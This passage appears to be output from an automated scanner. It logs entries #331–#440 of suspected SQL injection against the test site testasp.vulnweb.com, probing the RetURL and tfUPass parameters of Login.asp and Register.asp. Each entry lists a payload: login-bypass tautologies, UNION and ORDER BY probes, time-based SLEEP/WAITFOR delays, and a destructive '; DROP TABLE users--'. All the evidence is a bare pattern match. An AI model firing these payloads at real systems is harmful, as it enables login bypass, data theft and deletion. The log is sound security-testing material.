+----------------------------------------
+
+Vulnerability #331
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Register.asp
+Method: GET
+Parameter: RetURL
+Payload: 1' ORDER BY 3--
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:50:48
+----------------------------------------
+
+Vulnerability #332
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Login.asp
+Method: GET
+Parameter: RetURL
+Payload: 1' ORDER BY 2--
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:50:49
+----------------------------------------
+
+Vulnerability #333
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Register.asp
+Method: GET
+Parameter: RetURL
+Payload: '; DROP TABLE users--
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:50:49
+----------------------------------------
+
+Vulnerability #334
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Login.asp
+Method: GET
+Parameter: RetURL
+Payload: 1' ORDER BY 3--
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:50:51
+----------------------------------------
+
+Vulnerability #335
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Register.asp
+Method: GET
+Parameter: RetURL
+Payload: '; SELECT * FROM users--
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:50:51
+----------------------------------------
+
+Vulnerability #336
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Register.asp
+Method: GET
+Parameter: RetURL
+Payload: ' WAITFOR DELAY '0:0:5'--
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:50:52
+----------------------------------------
+
+Vulnerability #337
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Login.asp
+Method: GET
+Parameter: RetURL
+Payload: '; DROP TABLE users--
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:50:52
+----------------------------------------
+
+Vulnerability #338
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Register.asp
+Method: GET
+Parameter: RetURL
+Payload: 1' AND SLEEP(5)--
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:50:53
+----------------------------------------
+
+Vulnerability #339
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Login.asp
+Method: GET
+Parameter: RetURL
+Payload: '; SELECT * FROM users--
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:50:53
+----------------------------------------
+
+Vulnerability #340
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Register.asp
+Method: GET
+Parameter: RetURL
+Payload: ' OR sleep(5)='
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:50:55
+----------------------------------------
+
+Vulnerability #341
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Login.asp
+Method: GET
+Parameter: RetURL
+Payload: ' WAITFOR DELAY '0:0:5'--
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:50:55
+----------------------------------------
+
+Vulnerability #342
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Login.asp
+Method: GET
+Parameter: RetURL
+Payload: 1' AND SLEEP(5)--
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:50:56
+----------------------------------------
+
+Vulnerability #343
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Login.asp?RetURL=%2Fshowthread%2Easp%3Fid%3D2
+Method: POST
+Parameter: tfUPass
+Payload: '
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:50:57
+----------------------------------------
+
+Vulnerability #344
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Login.asp
+Method: GET
+Parameter: RetURL
+Payload: ' OR sleep(5)='
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:50:57
+----------------------------------------
+
+Vulnerability #345
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Login.asp?RetURL=%2Fshowthread%2Easp%3Fid%3D2
+Method: POST
+Parameter: tfUPass
+Payload: ' OR '1'='1
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:50:59
+----------------------------------------
+
+Vulnerability #346
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Login.asp?RetURL=%2Fshowthread%2Easp%3Fid%3D2
+Method: POST
+Parameter: tfUPass
+Payload: ' OR '1'='1'--
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:51:00
+----------------------------------------
+
+Vulnerability #347
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Login.asp?RetURL=%2Fshowthread%2Easp%3Fid%3D2
+Method: POST
+Parameter: tfUPass
+Payload: admin'--
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:51:03
+----------------------------------------
+
+Vulnerability #348
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Login.asp?RetURL=%2Fshowthread%2Easp%3Fid%3D2
+Method: POST
+Parameter: tfUPass
+Payload: 1' AND '1'='1
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:51:05
+----------------------------------------
+
+Vulnerability #349
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Login.asp?RetURL=%2Fshowthread%2Easp%3Fid%3D2
+Method: POST
+Parameter: tfUPass
+Payload: 1' AND '1'='2
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:51:06
+----------------------------------------
+
+Vulnerability #350
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Login.asp?RetURL=%2Fshowthread%2Easp%3Fid%3D2
+Method: POST
+Parameter: tfUPass
+Payload: ' UNION SELECT NULL,NULL--
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:51:09
+----------------------------------------
+
+Vulnerability #351
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Login.asp?RetURL=%2Fshowthread%2Easp%3Fid%3D2
+Method: POST
+Parameter: tfUPass
+Payload: 1' ORDER BY 1--
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:51:11
+----------------------------------------
+
+Vulnerability #352
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Register.asp
+Method: GET
+Parameter: RetURL
+Payload: '
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:51:13
+----------------------------------------
+
+Vulnerability #353
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Login.asp?RetURL=%2Fshowthread%2Easp%3Fid%3D2
+Method: POST
+Parameter: tfUPass
+Payload: 1' ORDER BY 2--
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:51:13
+----------------------------------------
+
+Vulnerability #354
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Register.asp
+Method: GET
+Parameter: RetURL
+Payload: ' OR '1'='1
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:51:14
+----------------------------------------
+
+Vulnerability #355
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Register.asp
+Method: GET
+Parameter: RetURL
+Payload: ' OR '1'='1'--
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:51:15
+----------------------------------------
+
+Vulnerability #356
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Login.asp?RetURL=%2Fshowthread%2Easp%3Fid%3D2
+Method: POST
+Parameter: tfUPass
+Payload: '; DROP TABLE users--
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:51:15
+----------------------------------------
+
+Vulnerability #357
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Register.asp
+Method: GET
+Parameter: RetURL
+Payload: ' OR '1'='1'#
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:51:17
+----------------------------------------
+
+Vulnerability #358
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Login.asp?RetURL=%2Fshowthread%2Easp%3Fid%3D2
+Method: POST
+Parameter: tfUPass
+Payload: '; SELECT * FROM users--
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:51:17
+----------------------------------------
+
+Vulnerability #359
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Register.asp
+Method: GET
+Parameter: RetURL
+Payload: admin'--
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:51:18
+----------------------------------------
+
+Vulnerability #360
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Login.asp?RetURL=%2Fshowthread%2Easp%3Fid%3D2
+Method: POST
+Parameter: tfUPass
+Payload: ' WAITFOR DELAY '0:0:5'--
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:51:23
+----------------------------------------
+
+Vulnerability #361
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Register.asp
+Method: GET
+Parameter: RetURL
+Payload: 1' AND '1'='1
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:51:23
+----------------------------------------
+
+Vulnerability #362
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Register.asp
+Method: GET
+Parameter: RetURL
+Payload: 1' AND '1'='2
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:51:24
+----------------------------------------
+
+Vulnerability #363
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Register.asp
+Method: GET
+Parameter: RetURL
+Payload: ' UNION SELECT NULL--
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:51:26
+----------------------------------------
+
+Vulnerability #364
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Register.asp
+Method: GET
+Parameter: RetURL
+Payload: ' UNION SELECT NULL,NULL--
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:51:27
+----------------------------------------
+
+Vulnerability #365
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Login.asp
+Method: GET
+Parameter: RetURL
+Payload: '
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:51:27
+----------------------------------------
+
+Vulnerability #366
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Register.asp
+Method: GET
+Parameter: RetURL
+Payload: '
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:51:28
+----------------------------------------
+
+Vulnerability #367
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Register.asp
+Method: GET
+Parameter: RetURL
+Payload: ' UNION SELECT NULL,NULL,NULL--
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:51:28
+----------------------------------------
+
+Vulnerability #368
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Login.asp
+Method: GET
+Parameter: RetURL
+Payload: ' OR '1'='1
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:51:28
+----------------------------------------
+
+Vulnerability #369
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Register.asp
+Method: GET
+Parameter: RetURL
+Payload: ' OR '1'='1
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:51:29
+----------------------------------------
+
+Vulnerability #370
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Register.asp
+Method: GET
+Parameter: RetURL
+Payload: 1' ORDER BY 1--
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:51:29
+----------------------------------------
+
+Vulnerability #371
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Login.asp
+Method: GET
+Parameter: RetURL
+Payload: ' OR '1'='1'--
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:51:30
+----------------------------------------
+
+Vulnerability #372
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Register.asp
+Method: GET
+Parameter: RetURL
+Payload: ' OR '1'='1'--
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:51:31
+----------------------------------------
+
+Vulnerability #373
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Register.asp
+Method: GET
+Parameter: RetURL
+Payload: 1' ORDER BY 2--
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:51:31
+----------------------------------------
+
+Vulnerability #374
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Login.asp
+Method: GET
+Parameter: RetURL
+Payload: ' OR '1'='1'#
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:51:31
+----------------------------------------
+
+Vulnerability #375
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Register.asp
+Method: GET
+Parameter: RetURL
+Payload: ' OR '1'='1'#
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:51:32
+----------------------------------------
+
+Vulnerability #376
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Register.asp
+Method: GET
+Parameter: RetURL
+Payload: 1' ORDER BY 3--
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:51:32
+----------------------------------------
+
+Vulnerability #377
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Login.asp
+Method: GET
+Parameter: RetURL
+Payload: admin'--
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:51:32
+----------------------------------------
+
+Vulnerability #378
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Register.asp
+Method: GET
+Parameter: RetURL
+Payload: admin'--
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:51:33
+----------------------------------------
+
+Vulnerability #379
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Register.asp
+Method: GET
+Parameter: RetURL
+Payload: '; DROP TABLE users--
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:51:33
+----------------------------------------
+
+Vulnerability #380
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Login.asp
+Method: GET
+Parameter: RetURL
+Payload: 1' AND '1'='1
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:51:33
+----------------------------------------
+
+Vulnerability #381
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Register.asp
+Method: GET
+Parameter: RetURL
+Payload: '; SELECT * FROM users--
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:51:35
+----------------------------------------
+
+Vulnerability #382
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Register.asp
+Method: GET
+Parameter: RetURL
+Payload: 1' AND '1'='1
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:51:35
+----------------------------------------
+
+Vulnerability #383
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Login.asp
+Method: GET
+Parameter: RetURL
+Payload: 1' AND '1'='2
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:51:35
+----------------------------------------
+
+Vulnerability #384
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Register.asp
+Method: GET
+Parameter: RetURL
+Payload: ' WAITFOR DELAY '0:0:5'--
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:51:36
+----------------------------------------
+
+Vulnerability #385
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Register.asp
+Method: GET
+Parameter: RetURL
+Payload: 1' AND '1'='2
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:51:36
+----------------------------------------
+
+Vulnerability #386
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Login.asp
+Method: GET
+Parameter: RetURL
+Payload: ' UNION SELECT NULL--
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:51:36
+----------------------------------------
+
+Vulnerability #387
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Register.asp
+Method: GET
+Parameter: RetURL
+Payload: 1' AND SLEEP(5)--
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:51:37
+----------------------------------------
+
+Vulnerability #388
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Register.asp
+Method: GET
+Parameter: RetURL
+Payload: ' UNION SELECT NULL--
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:51:37
+----------------------------------------
+
+Vulnerability #389
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Login.asp
+Method: GET
+Parameter: RetURL
+Payload: ' UNION SELECT NULL,NULL--
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:51:38
+----------------------------------------
+
+Vulnerability #390
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Register.asp
+Method: GET
+Parameter: RetURL
+Payload: ' OR sleep(5)='
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:51:39
+----------------------------------------
+
+Vulnerability #391
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Register.asp
+Method: GET
+Parameter: RetURL
+Payload: ' UNION SELECT NULL,NULL--
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:51:39
+----------------------------------------
+
+Vulnerability #392
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Login.asp
+Method: GET
+Parameter: RetURL
+Payload: ' UNION SELECT NULL,NULL,NULL--
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:51:39
+----------------------------------------
+
+Vulnerability #393
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Register.asp
+Method: GET
+Parameter: RetURL
+Payload: ' UNION SELECT NULL,NULL,NULL--
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:51:40
+----------------------------------------
+
+Vulnerability #394
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Login.asp
+Method: GET
+Parameter: RetURL
+Payload: 1' ORDER BY 1--
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:51:40
+----------------------------------------
+
+Vulnerability #395
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Register.asp
+Method: GET
+Parameter: RetURL
+Payload: 1' ORDER BY 1--
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:51:41
+----------------------------------------
+
+Vulnerability #396
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Login.asp?RetURL=%2Fshowthread%2Easp%3Fid%3D3
+Method: POST
+Parameter: tfUPass
+Payload: '
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:51:41
+----------------------------------------
+
+Vulnerability #397
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Login.asp
+Method: GET
+Parameter: RetURL
+Payload: 1' ORDER BY 2--
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:51:42
+----------------------------------------
+
+Vulnerability #398
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Register.asp
+Method: GET
+Parameter: RetURL
+Payload: 1' ORDER BY 2--
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:51:43
+----------------------------------------
+
+Vulnerability #399
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Login.asp
+Method: GET
+Parameter: RetURL
+Payload: 1' ORDER BY 3--
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:51:43
+----------------------------------------
+
+Vulnerability #400
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Login.asp?RetURL=%2Fshowthread%2Easp%3Fid%3D3
+Method: POST
+Parameter: tfUPass
+Payload: ' OR '1'='1
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:51:43
+----------------------------------------
+
+Vulnerability #401
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Register.asp
+Method: GET
+Parameter: RetURL
+Payload: 1' ORDER BY 3--
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:51:44
+----------------------------------------
+
+Vulnerability #402
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Login.asp
+Method: GET
+Parameter: RetURL
+Payload: '; DROP TABLE users--
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:51:44
+----------------------------------------
+
+Vulnerability #403
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Login.asp?RetURL=%2Fshowthread%2Easp%3Fid%3D3
+Method: POST
+Parameter: tfUPass
+Payload: ' OR '1'='1'--
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:51:45
+----------------------------------------
+
+Vulnerability #404
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Register.asp
+Method: GET
+Parameter: RetURL
+Payload: '; DROP TABLE users--
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:51:45
+----------------------------------------
+
+Vulnerability #405
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Login.asp
+Method: GET
+Parameter: RetURL
+Payload: '; SELECT * FROM users--
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:51:45
+----------------------------------------
+
+Vulnerability #406
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Register.asp
+Method: GET
+Parameter: RetURL
+Payload: '; SELECT * FROM users--
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:51:47
+----------------------------------------
+
+Vulnerability #407
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Login.asp
+Method: GET
+Parameter: RetURL
+Payload: ' WAITFOR DELAY '0:0:5'--
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:51:47
+----------------------------------------
+
+Vulnerability #408
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Login.asp?RetURL=%2Fshowthread%2Easp%3Fid%3D3
+Method: POST
+Parameter: tfUPass
+Payload: admin'--
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:51:48
+----------------------------------------
+
+Vulnerability #409
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Register.asp
+Method: GET
+Parameter: RetURL
+Payload: ' WAITFOR DELAY '0:0:5'--
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:51:48
+----------------------------------------
+
+Vulnerability #410
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Login.asp
+Method: GET
+Parameter: RetURL
+Payload: 1' AND SLEEP(5)--
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:51:48
+----------------------------------------
+
+Vulnerability #411
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Login.asp?RetURL=%2Fshowthread%2Easp%3Fid%3D3
+Method: POST
+Parameter: tfUPass
+Payload: 1' AND '1'='1
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:51:49
+----------------------------------------
+
+Vulnerability #412
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Register.asp
+Method: GET
+Parameter: RetURL
+Payload: 1' AND SLEEP(5)--
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:51:49
+----------------------------------------
+
+Vulnerability #413
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Login.asp
+Method: GET
+Parameter: RetURL
+Payload: ' OR sleep(5)='
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:51:49
+----------------------------------------
+
+Vulnerability #414
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Login.asp?RetURL=%2Fshowthread%2Easp%3Fid%3D3
+Method: POST
+Parameter: tfUPass
+Payload: 1' AND '1'='2
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:51:50
+----------------------------------------
+
+Vulnerability #415
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Register.asp
+Method: GET
+Parameter: RetURL
+Payload: ' OR sleep(5)='
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:51:51
+----------------------------------------
+
+Vulnerability #416
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Login.asp?RetURL=%2Fshowthread%2Easp%3Fid%3D3
+Method: POST
+Parameter: tfUPass
+Payload: ' UNION SELECT NULL,NULL--
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:51:53
+----------------------------------------
+
+Vulnerability #417
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Login.asp?RetURL=%2Fshowthread%2Easp%3Fid%3D4
+Method: POST
+Parameter: tfUPass
+Payload: '
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:51:53
+----------------------------------------
+
+Vulnerability #418
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Login.asp?RetURL=%2Fshowthread%2Easp%3Fid%3D4
+Method: POST
+Parameter: tfUPass
+Payload: ' OR '1'='1
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:51:55
+----------------------------------------
+
+Vulnerability #419
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Login.asp?RetURL=%2Fshowthread%2Easp%3Fid%3D3
+Method: POST
+Parameter: tfUPass
+Payload: 1' ORDER BY 1--
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:51:56
+----------------------------------------
+
+Vulnerability #420
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Login.asp?RetURL=%2Fshowthread%2Easp%3Fid%3D4
+Method: POST
+Parameter: tfUPass
+Payload: ' OR '1'='1'--
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:51:57
+----------------------------------------
+
+Vulnerability #421
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Login.asp?RetURL=%2Fshowthread%2Easp%3Fid%3D3
+Method: POST
+Parameter: tfUPass
+Payload: 1' ORDER BY 2--
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:51:57
+----------------------------------------
+
+Vulnerability #422
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Login.asp?RetURL=%2Fshowthread%2Easp%3Fid%3D4
+Method: POST
+Parameter: tfUPass
+Payload: admin'--
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:51:59
+----------------------------------------
+
+Vulnerability #423
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Login.asp?RetURL=%2Fshowthread%2Easp%3Fid%3D3
+Method: POST
+Parameter: tfUPass
+Payload: '; DROP TABLE users--
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:52:00
+----------------------------------------
+
+Vulnerability #424
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Login.asp?RetURL=%2Fshowthread%2Easp%3Fid%3D4
+Method: POST
+Parameter: tfUPass
+Payload: 1' AND '1'='1
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:52:01
+----------------------------------------
+
+Vulnerability #425
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Login.asp?RetURL=%2Fshowthread%2Easp%3Fid%3D3
+Method: POST
+Parameter: tfUPass
+Payload: '; SELECT * FROM users--
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:52:01
+----------------------------------------
+
+Vulnerability #426
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Login.asp?RetURL=%2Fshowthread%2Easp%3Fid%3D4
+Method: POST
+Parameter: tfUPass
+Payload: 1' AND '1'='2
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:52:02
+----------------------------------------
+
+Vulnerability #427
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Login.asp?RetURL=%2Fshowthread%2Easp%3Fid%3D3
+Method: POST
+Parameter: tfUPass
+Payload: ' WAITFOR DELAY '0:0:5'--
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:52:07
+----------------------------------------
+
+Vulnerability #428
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Login.asp?RetURL=%2Fshowthread%2Easp%3Fid%3D4
+Method: POST
+Parameter: tfUPass
+Payload: ' UNION SELECT NULL,NULL--
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:52:09
+----------------------------------------
+
+Vulnerability #429
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Login.asp
+Method: GET
+Parameter: RetURL
+Payload: '
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:52:11
+----------------------------------------
+
+Vulnerability #430
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Login.asp?RetURL=%2Fshowthread%2Easp%3Fid%3D4
+Method: POST
+Parameter: tfUPass
+Payload: 1' ORDER BY 1--
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:52:11
+----------------------------------------
+
+Vulnerability #431
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Login.asp
+Method: GET
+Parameter: RetURL
+Payload: ' OR '1'='1
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:52:12
+----------------------------------------
+
+Vulnerability #432
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Login.asp?RetURL=%2Fshowthread%2Easp%3Fid%3D4
+Method: POST
+Parameter: tfUPass
+Payload: 1' ORDER BY 2--
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:52:13
+----------------------------------------
+
+Vulnerability #433
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Login.asp
+Method: GET
+Parameter: RetURL
+Payload: ' OR '1'='1'--
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:52:14
+----------------------------------------
+
+Vulnerability #434
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Login.asp
+Method: GET
+Parameter: RetURL
+Payload: ' OR '1'='1'#
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:52:15
+----------------------------------------
+
+Vulnerability #435
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Login.asp?RetURL=%2Fshowthread%2Easp%3Fid%3D4
+Method: POST
+Parameter: tfUPass
+Payload: '; DROP TABLE users--
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:52:15
+----------------------------------------
+
+Vulnerability #436
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Login.asp
+Method: GET
+Parameter: RetURL
+Payload: admin'--
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:52:16
+----------------------------------------
+
+Vulnerability #437
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Login.asp?RetURL=%2Fshowthread%2Easp%3Fid%3D4
+Method: POST
+Parameter: tfUPass
+Payload: '; SELECT * FROM users--
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:52:17
+----------------------------------------
+
+Vulnerability #438
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Login.asp
+Method: GET
+Parameter: RetURL
+Payload: 1' AND '1'='1
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:52:18
+----------------------------------------
+
+Vulnerability #439
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Login.asp
+Method: GET
+Parameter: RetURL
+Payload: 1' AND '1'='2
+Evidence: Found pattern: sql
+Timestamp: 2026-03-15 00:52:23
+----------------------------------------
+
+Vulnerability #440
+Type: SQL Injection
+URL: http://testasp.vulnweb.com/Login.asp?RetURL=%2Fshowthread%2Easp%3Fid%3D4
+Method: POST
+Parameter: tfUPass
